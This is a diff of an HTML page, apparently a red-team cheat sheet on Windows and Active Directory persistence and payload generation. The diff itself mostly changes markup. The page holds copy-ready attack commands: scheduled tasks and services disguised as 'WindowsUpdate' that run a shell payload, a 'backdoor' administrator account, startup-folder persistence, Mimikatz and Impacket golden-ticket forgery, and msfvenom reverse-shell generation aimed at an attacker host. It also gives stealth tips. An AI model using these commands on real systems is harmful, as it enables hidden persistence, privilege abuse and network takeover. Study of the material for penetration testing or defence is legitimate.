-let res = copyTextToClipboard(`# Run at logon — current user\nschtasks /create /tn \"WindowsUpdate\" /tr \"C:\\Windows\\Temp\\shell.exe\" \\\n  /sc onlogon /ru %USERNAME% /f\n\n# Run every minute — requires admin for SYSTEM\nschtasks /create /tn \"SystemHealth\" /tr \"C:\\Windows\\Temp\\shell.exe\" \\\n  /sc minute /mo 1 /ru SYSTEM /f\n\n# Verify\nschtasks /query /tn \"WindowsUpdate\"\n\n# Remove\nschtasks /delete /tn \"WindowsUpdate\" /f\n`);copyBtnbtn_f904c14384084143bea9b9cbf414be54.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f904c14384084143bea9b9cbf414be54.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_5716cb80007b43f0946fa64ca695c1d1=document.querySelector('button[name=btn_5716cb80007b43f0946fa64ca695c1d1]');
+copyBtnbtn_5716cb80007b43f0946fa64ca695c1d1.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Run at logon — current user\nschtasks /create /tn \"WindowsUpdate\" /tr \"C:\\Windows\\Temp\\shell.exe\" \\\n  /sc onlogon /ru %USERNAME% /f\n\n# Run every minute — requires admin for SYSTEM\nschtasks /create /tn \"SystemHealth\" /tr \"C:\\Windows\\Temp\\shell.exe\" \\\n  /sc minute /mo 1 /ru SYSTEM /f\n\n# Verify\nschtasks /query /tn \"WindowsUpdate\"\n\n# Remove\nschtasks /delete /tn \"WindowsUpdate\" /f\n`);copyBtnbtn_5716cb80007b43f0946fa64ca695c1d1.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_5716cb80007b43f0946fa64ca695c1d1.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Run at logon &#8212; current user
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Run at logon &#8212; current user
 </span>schtasks /create /tn <span style="color: var(--clr-string); background-color: var(--bg-string);">"WindowsUpdate"</span> /tr <span style="color: var(--clr-string); background-color: var(--bg-string);">"C:\Windows\Temp\shell.exe"</span> <span style="color: #2fafff;">\</span>
   /sc onlogon /ru %USERNAME% /f
 
@@ -1140,44 +1123,44 @@ let res = copyTextToClipboard(`# Run at logon — current user\nschtasks /create
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Remove
 </span>schtasks /delete /tn <span style="color: var(--clr-string); background-color: var(--bg-string);">"WindowsUpdate"</span> /f
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgca6dcf3" class="outline-3">
-<h3 id="orgca6dcf3">New Local Admin User</h3>
-<div class="outline-text-3" id="text-orgca6dcf3">
+<div id="outline-container-org84f599a" class="outline-3">
+<h3 id="org84f599a">New Local Admin User</h3>
+<div class="outline-text-3" id="text-org84f599a">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_d0f372ea25204879b68745089608bd34>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_faeb355be3994f1d90cca1b0768f0b78>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_d0f372ea25204879b68745089608bd34=document.querySelector('button[name=btn_d0f372ea25204879b68745089608bd34]');
-copyBtnbtn_d0f372ea25204879b68745089608bd34.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`net user backdoor Password123! /add\nnet localgroup administrators backdoor /add\n\n# Verify\nnet user backdoor\n`);copyBtnbtn_d0f372ea25204879b68745089608bd34.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_d0f372ea25204879b68745089608bd34.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_faeb355be3994f1d90cca1b0768f0b78=document.querySelector('button[name=btn_faeb355be3994f1d90cca1b0768f0b78]');
+copyBtnbtn_faeb355be3994f1d90cca1b0768f0b78.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`net user backdoor Password123! /add\nnet localgroup administrators backdoor /add\n\n# Verify\nnet user backdoor\n`);copyBtnbtn_faeb355be3994f1d90cca1b0768f0b78.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_faeb355be3994f1d90cca1b0768f0b78.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">net user backdoor Password123! /add
+<pre class="src src-shell"><code>net user backdoor Password123! /add
 net localgroup administrators backdoor /add
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Verify
 </span>net user backdoor
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org785d741" class="outline-3">
-<h3 id="org785d741">Windows Service</h3>
-<div class="outline-text-3" id="text-org785d741">
+<div id="outline-container-org119dbdc" class="outline-3">
+<h3 id="org119dbdc">Windows Service</h3>
+<div class="outline-text-3" id="text-org119dbdc">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_f7d45e1d2d714d82bbd8766fca69e20b>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8a0c6d29e434414fb9ea3a009f49bf3e>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_f7d45e1d2d714d82bbd8766fca69e20b=document.querySelector('button[name=btn_f7d45e1d2d714d82bbd8766fca69e20b]');
-copyBtnbtn_f7d45e1d2d714d82bbd8766fca69e20b.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Create service running payload as SYSTEM\nsc create \"WindowsUpdate\" binpath= \"C:\\Windows\\Temp\\shell.exe\" \\\n  start= auto obj= \"LocalSystem\"\n\nsc start \"WindowsUpdate\"\n\n# Cleanup\nsc stop \"WindowsUpdate\"\nsc delete \"WindowsUpdate\"\n`);copyBtnbtn_f7d45e1d2d714d82bbd8766fca69e20b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f7d45e1d2d714d82bbd8766fca69e20b.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_8a0c6d29e434414fb9ea3a009f49bf3e=document.querySelector('button[name=btn_8a0c6d29e434414fb9ea3a009f49bf3e]');
+copyBtnbtn_8a0c6d29e434414fb9ea3a009f49bf3e.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Create service running payload as SYSTEM\nsc create \"WindowsUpdate\" binpath= \"C:\\Windows\\Temp\\shell.exe\" \\\n  start= auto obj= \"LocalSystem\"\n\nsc start \"WindowsUpdate\"\n\n# Cleanup\nsc stop \"WindowsUpdate\"\nsc delete \"WindowsUpdate\"\n`);copyBtnbtn_8a0c6d29e434414fb9ea3a009f49bf3e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8a0c6d29e434414fb9ea3a009f49bf3e.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Create service running payload as SYSTEM
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Create service running payload as SYSTEM
 </span>sc create <span style="color: var(--clr-string); background-color: var(--bg-string);">"WindowsUpdate"</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">binpath</span>= <span style="color: var(--clr-string); background-color: var(--bg-string);">"C:\Windows\Temp\shell.exe"</span> <span style="color: #2fafff;">\</span>
   <span style="color: var(--clr-variable); background-color: var(--bg-variable);">start</span>= auto <span style="color: var(--clr-variable); background-color: var(--bg-variable);">obj</span>= <span style="color: var(--clr-string); background-color: var(--bg-string);">"LocalSystem"</span>
 
@@ -1186,34 +1169,34 @@ sc start <span style="color: var(--clr-string); background-color: var(--bg-strin
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Cleanup
 </span>sc stop <span style="color: var(--clr-string); background-color: var(--bg-string);">"WindowsUpdate"</span>
 sc delete <span style="color: var(--clr-string); background-color: var(--bg-string);">"WindowsUpdate"</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org630624f" class="outline-3">
-<h3 id="org630624f">Startup Folder</h3>
-<div class="outline-text-3" id="text-org630624f">
+<div id="outline-container-orge6dc569" class="outline-3">
+<h3 id="orge6dc569">Startup Folder</h3>
+<div class="outline-text-3" id="text-orge6dc569">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_eacf4dc298fc40108a216afee8fecdc3>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_afbc2627c4c74c969a2e21cafafee4ee>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_eacf4dc298fc40108a216afee8fecdc3=document.querySelector('button[name=btn_eacf4dc298fc40108a216afee8fecdc3]');
-copyBtnbtn_eacf4dc298fc40108a216afee8fecdc3.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Current user\ncopy shell.exe \"%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\\"\n\n# All users (requires admin)\ncopy shell.exe \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\\"\n`);copyBtnbtn_eacf4dc298fc40108a216afee8fecdc3.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_eacf4dc298fc40108a216afee8fecdc3.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_afbc2627c4c74c969a2e21cafafee4ee=document.querySelector('button[name=btn_afbc2627c4c74c969a2e21cafafee4ee]');
+copyBtnbtn_afbc2627c4c74c969a2e21cafafee4ee.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Current user\ncopy shell.exe \"%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\\"\n\n# All users (requires admin)\ncopy shell.exe \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\\"\n`);copyBtnbtn_afbc2627c4c74c969a2e21cafafee4ee.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_afbc2627c4c74c969a2e21cafafee4ee.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Current user
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Current user
 </span>copy shell.exe <span style="color: var(--clr-string); background-color: var(--bg-string);">"%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\"
 
 # All users (requires admin)
 copy shell.exe "</span>C:\ProgramData\Microsoft\Windows\Start Menu\Programs\Startup<span style="color: var(--clr-string); background-color: var(--bg-string);">\"</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgfa166b4" class="outline-3">
-<h3 id="orgfa166b4">Golden Ticket (AD — post DCSync)</h3>
-<div class="outline-text-3" id="text-orgfa166b4">
+<div id="outline-container-org1392342" class="outline-3">
+<h3 id="org1392342">Golden Ticket (AD — post DCSync)</h3>
+<div class="outline-text-3" id="text-org1392342">
 <p>
 After obtaining the KRBTGT hash via DCSync or NTDS dump, forge
 Kerberos tickets that grant persistent DA access — survives
@@ -1221,15 +1204,15 @@ password resets unless KRBTGT is rotated twice.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_47598e234e774db1b5ecc0f6efaf5ecb>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_c1c6e58f79fb4a60966d5a10fa7b765f>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_47598e234e774db1b5ecc0f6efaf5ecb=document.querySelector('button[name=btn_47598e234e774db1b5ecc0f6efaf5ecb]');
-copyBtnbtn_47598e234e774db1b5ecc0f6efaf5ecb.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Mimikatz\nkerberos::golden /user:Administrator /domain:domain.local \\\n  /sid:S-1-5-21-... /krbtgt:KRBTGT_HASH /id:500\n\n# Use ticket\nkerberos::ptt ticket.kirbi\n\n# Or Impacket from Linux\nimpacket-ticketer -nthash KRBTGT_HASH \\\n  -domain-sid S-1-5-21-... \\\n  -domain domain.local Administrator\nexport KRB5CCNAME=Administrator.ccache\nimpacket-psexec -k -no-pass domain.local/Administrator@$DC\n`);copyBtnbtn_47598e234e774db1b5ecc0f6efaf5ecb.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_47598e234e774db1b5ecc0f6efaf5ecb.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_c1c6e58f79fb4a60966d5a10fa7b765f=document.querySelector('button[name=btn_c1c6e58f79fb4a60966d5a10fa7b765f]');
+copyBtnbtn_c1c6e58f79fb4a60966d5a10fa7b765f.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Mimikatz\nkerberos::golden /user:Administrator /domain:domain.local \\\n  /sid:S-1-5-21-... /krbtgt:KRBTGT_HASH /id:500\n\n# Use ticket\nkerberos::ptt ticket.kirbi\n\n# Or Impacket from Linux\nimpacket-ticketer -nthash KRBTGT_HASH \\\n  -domain-sid S-1-5-21-... \\\n  -domain domain.local Administrator\nexport KRB5CCNAME=Administrator.ccache\nimpacket-psexec -k -no-pass domain.local/Administrator@$DC\n`);copyBtnbtn_c1c6e58f79fb4a60966d5a10fa7b765f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c1c6e58f79fb4a60966d5a10fa7b765f.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Mimikatz
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Mimikatz
 </span>kerberos::golden /user:Administrator /domain:domain.local <span style="color: #2fafff;">\</span>
   /sid:S-1-5-21-... /krbtgt:KRBTGT_HASH /id:500
 
@@ -1242,24 +1225,24 @@ let res = copyTextToClipboard(`# Mimikatz\nkerberos::golden /user:Administrator 
   -domain domain.local Administrator
 <span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">export</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">KRB5CCNAME</span>=Administrator.ccache
 impacket-psexec -k -no-pass domain.local/Administrator@$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">DC</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
-<div id="outline-container-org9429dfd" class="outline-2">
-<h2 id="org9429dfd">3. Payload Generation</h2>
-<div class="outline-text-2" id="text-org9429dfd">
+<div id="outline-container-orgbc55e63" class="outline-2">
+<h2 id="orgbc55e63">3. Payload Generation</h2>
+<div class="outline-text-2" id="text-orgbc55e63">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_39ba84e1181b4a209df7f16045a295e8>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_a07ee33b49ba4a4a99501dc30b08e118>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_39ba84e1181b4a209df7f16045a295e8=document.querySelector('button[name=btn_39ba84e1181b4a209df7f16045a295e8]');
-copyBtnbtn_39ba84e1181b4a209df7f16045a295e8.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Windows reverse shell EXE\nmsfvenom -p windows/x64/shell_reverse_tcp \\\n  LHOST=$ATTACKER LPORT=4444 -f exe -o shell.exe\n\n# With staged Meterpreter for more features\nmsfvenom -p windows/x64/meterpreter/reverse_tcp \\\n  LHOST=$ATTACKER LPORT=4444 -f exe -o meter.exe\n\n# Linux ELF\nmsfvenom -p linux/x64/shell_reverse_tcp \\\n  LHOST=$ATTACKER LPORT=4444 -f elf -o shell.elf\nchmod +x shell.elf\n`);copyBtnbtn_39ba84e1181b4a209df7f16045a295e8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_39ba84e1181b4a209df7f16045a295e8.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_a07ee33b49ba4a4a99501dc30b08e118=document.querySelector('button[name=btn_a07ee33b49ba4a4a99501dc30b08e118]');
+copyBtnbtn_a07ee33b49ba4a4a99501dc30b08e118.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Windows reverse shell EXE\nmsfvenom -p windows/x64/shell_reverse_tcp \\\n  LHOST=$ATTACKER LPORT=4444 -f exe -o shell.exe\n\n# With staged Meterpreter for more features\nmsfvenom -p windows/x64/meterpreter/reverse_tcp \\\n  LHOST=$ATTACKER LPORT=4444 -f exe -o meter.exe\n\n# Linux ELF\nmsfvenom -p linux/x64/shell_reverse_tcp \\\n  LHOST=$ATTACKER LPORT=4444 -f elf -o shell.elf\nchmod +x shell.elf\n`);copyBtnbtn_a07ee33b49ba4a4a99501dc30b08e118.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a07ee33b49ba4a4a99501dc30b08e118.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Windows reverse shell EXE
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Windows reverse shell EXE
 </span>msfvenom -p windows/x64/shell_reverse_tcp <span style="color: #2fafff;">\</span>
   <span style="color: var(--clr-variable); background-color: var(--bg-variable);">LHOST</span>=$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">ATTACKER</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">LPORT</span>=4444 -f exe -o shell.exe
 
@@ -1271,13 +1254,13 @@ let res = copyTextToClipboard(`# Windows reverse shell EXE\nmsfvenom -p windows/
 </span>msfvenom -p linux/x64/shell_reverse_tcp <span style="color: #2fafff;">\</span>
   <span style="color: var(--clr-variable); background-color: var(--bg-variable);">LHOST</span>=$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">ATTACKER</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">LPORT</span>=4444 -f elf -o shell.elf
 chmod +x shell.elf
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org7c7f101" class="outline-2">
-<h2 id="org7c7f101">Tips</h2>
-<div class="outline-text-2" id="text-org7c7f101">
+<div id="outline-container-org5876c1f" class="outline-2">
+<h2 id="org5876c1f">Tips</h2>
+<div class="outline-text-2" id="text-org5876c1f">
 <ul class="org-ul">
 <li>SSH authorised keys is the cleanest Linux persistence — no
 process running, no cron noise, looks legitimate</li>
@@ -1296,20 +1279,6 @@ only relevant after full AD compromise</li>
 </div>
 </div>
 <div id="postamble" class="status">
-<div id='generated-footer' class='generated'><footer>
- <nav>
-<div class='separator'></div>
-<a class='nav-author'href='https://gregoryhugaerts.github.io' >
-gregoryhugaerts.github.io
-</a>
-<input id='nav-toggle-bot' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-bot'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-</ul>
-</nav>
-</footer>
-</div>
 <script type="text/javascript">
 <!--/*--><![CDATA[/*><!--*/
 if (!document.cookie.split('; ').find(r => r.startsWith('mode'))) {
@@ -1317,7 +1286,6 @@ document.cookie = 'mode=dark'
 }
 document.cookie = 'light=modus-operandi-tinted'
 document.cookie = 'dark=modus-vivendi-tinted'
-document.cookie = 'options=collapsing:t__src-lang:t';
 /*
 ;; nice-org-html.js
 ;;==============================================================================
